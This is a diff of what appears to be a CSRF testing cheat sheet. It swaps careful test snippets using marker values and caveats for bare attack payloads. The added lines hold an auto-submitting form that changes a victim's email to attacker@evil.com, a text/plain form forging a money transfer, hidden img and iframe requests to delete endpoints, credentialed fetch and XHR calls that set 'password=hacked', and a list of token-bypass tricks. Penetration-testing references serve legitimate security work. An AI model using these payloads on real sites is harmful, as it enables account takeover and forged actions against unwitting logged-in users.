@@ -37,118 +37,96 @@ Cross-Site Request Forgery makes a browser send a state-changing request using a
 
 <details open>
 
-<summary>Form and Navigation Requests</summary>
+<summary>Auto-Submit Forms</summary>
 
-{% code title="Submit a profile change" overflow="wrap" %}
-```html
-<form id="poc" action="https://app.example/account/display-name" method="post">
-  <input type="hidden" name="display_name" value="csrf-marker">
-</form>
-<script>document.getElementById("poc").submit()</script>
+{% code title="Auto-submit hidden form" overflow="wrap" %}
+```text
+<form action="https://TARGET/change-email" method="POST"><input type="hidden" name="email" value="attacker@evil.com"/></form><script>document.forms[0].submit();</script>
 ```
 {% endcode %}
 
-Use the actual parameter names and confirm the profile changes while logged in. Cross-site cookies may be excluded by SameSite.
-
-{% code title="Multipart form submission" overflow="wrap" %}
-```html
-<form action="https://app.example/account/display-name" method="post" enctype="multipart/form-data">
-  <input name="display_name" value="multipart-marker">
-  <button>Submit</button>
-</form>
+{% code title="JSON body via form enctype trick" overflow="wrap" %}
+```text
+<form action="https://TARGET/transfer" method="POST" enctype="text/plain"><input name='{"amount":1000,"to":"attacker","ignore":"'value='"}'/></form><script>document.forms[0].submit();</script>
 ```
 {% endcode %}
 
-Check whether the handler accepts this encoding without validating a session-bound token.
-
-{% code title="Top-level navigation to a state-changing GET" overflow="wrap" %}
-```html
-<a href="https://app.example/settings?timezone=UTC">Open settings action</a>
+{% code title="GET-based CSRF via image tag" overflow="wrap" %}
+```text
+<img src="https://TARGET/delete?id=1" style="display:none">
 ```
 {% endcode %}
 
-SameSite=Lax normally permits cookies on cross-site top-level safe-method navigation. An image request has different cookie behavior.
+{% code title="GET-based CSRF via iframe" overflow="wrap" %}
+```text
+<iframe src="https://TARGET/action?param=value" style="display:none"></iframe>
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>JavaScript Request Formats</summary>
+<summary>XHR / Fetch CSRF</summary>
 
-{% code title="Send a simple form-encoded request" overflow="wrap" %}
-```javascript
-fetch("https://app.example/account/display-name", {
-  method: "POST", credentials: "include",
-  headers: {"Content-Type": "application/x-www-form-urlencoded"},
-  body: new URLSearchParams({display_name: "fetch-marker"})
-});
+{% code title="Fetch API CSRF with credentials" overflow="wrap" %}
+```text
+<script>fetch("https://TARGET/api/change-password",{method:"POST",credentials:"include",headers:{"Content-Type":"application/x-www-form-urlencoded"},body:"password=hacked"})</script>
 ```
 {% endcode %}
 
-A simple request can be sent without preflight. The browser may block response access while the action still occurs.
-
-{% code title="Probe permissive JSON handling" overflow="wrap" %}
-```javascript
-fetch("https://app.example/preferences", {
-  method: "POST", credentials: "include",
-  headers: {"Content-Type": "text/plain"},
-  body: JSON.stringify({theme: "light"})
-});
+{% code title="XHR CSRF with credentials" overflow="wrap" %}
+```text
+<script>var x=new XMLHttpRequest();x.open("POST","https://TARGET/api/action");x.withCredentials=true;x.setRequestHeader("Content-Type","application/x-www-form-urlencoded");x.send("param=value");</script>
 ```
 {% endcode %}
 
-This matters only if the server parses JSON despite the text/plain media type.
-
-{% code title="Check a JSON request requiring preflight" overflow="wrap" %}
-```javascript
-fetch("https://app.example/preferences", {
-  method: "POST", credentials: "include",
-  headers: {"Content-Type": "application/json"},
-  body: JSON.stringify({theme: "light"})
-});
+{% code title="JSON CSRF via fetch (needs permissive CORS)" overflow="wrap" %}
+```text
+<script>fetch("https://TARGET/api/action",{method:"POST",credentials:"include",headers:{"Content-Type":"application/json"},body:JSON.stringify({key:"value"})})</script>
 ```
 {% endcode %}
-
-application/json normally triggers an OPTIONS preflight. Confirm the actual POST is sent, rather than treating a preflight response as proof.
 
 </details>
 
 <details open>
 
-<summary>Token and Session Controls</summary>
+<summary>Token Bypass</summary>
 
-{% code title="Compare missing and empty tokens" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/account/display-name' -b session-a.txt --data 'display_name=missing-token'
-curl -i 'https://app.example/account/display-name' -b session-a.txt --data 'display_name=empty-token&csrf_token='
+{% code title="Test if token is actually validated" overflow="wrap" %}
+```text
+Remove CSRF token parameter entirely
 ```
 {% endcode %}
 
-Use curl for server-side validation checks; it does not reproduce browser SameSite restrictions.
-
-{% code title="Replay a token under a different session" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/account/display-name' -b session-b.txt --data-urlencode 'display_name=binding-marker' --data-urlencode 'csrf_token=TOKEN_FROM_SESSION_A'
+{% code title="Test for empty token acceptance" overflow="wrap" %}
+```text
+Use empty string as CSRF token value
 ```
 {% endcode %}
 
-Both sessions should belong to your test accounts. Acceptance suggests missing binding, subject to how the token scheme is designed.
-
-{% code title="Compare Origin and Referer validation" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/account/display-name' -b session-a.txt -H 'Origin: https://other.example' -H 'Referer: https://other.example/poc' --data 'display_name=origin-marker'
+{% code title="Test if token is tied to session" overflow="wrap" %}
+```text
+Swap CSRF token from another session
 ```
 {% endcode %}
 
-Browser scripts cannot arbitrarily set these headers. This checks server policy before a browser proof.
-
-{% code title="Inspect session cookie attributes" overflow="wrap" %}
-```bash
-curl -sS -D - -o /dev/null 'https://app.example/login'
+{% code title="Method override bypass" overflow="wrap" %}
+```text
+Change POST to GET and move params to query string
 ```
 {% endcode %}
 
-Review Set-Cookie for SameSite, Secure, and scope. Token reuse alone is not a vulnerability; many valid schemes intentionally reuse session tokens.
+{% code title="Content-Type bypass (avoids preflight)" overflow="wrap" %}
+```text
+Change Content-Type to text/plain or multipart/form-data
+```
+{% endcode %}
+
+{% code title="Test for token reuse / non-rotation" overflow="wrap" %}
+```text
+Use same CSRF token value twice
+```
+{% endcode %}
 
 </details>
-
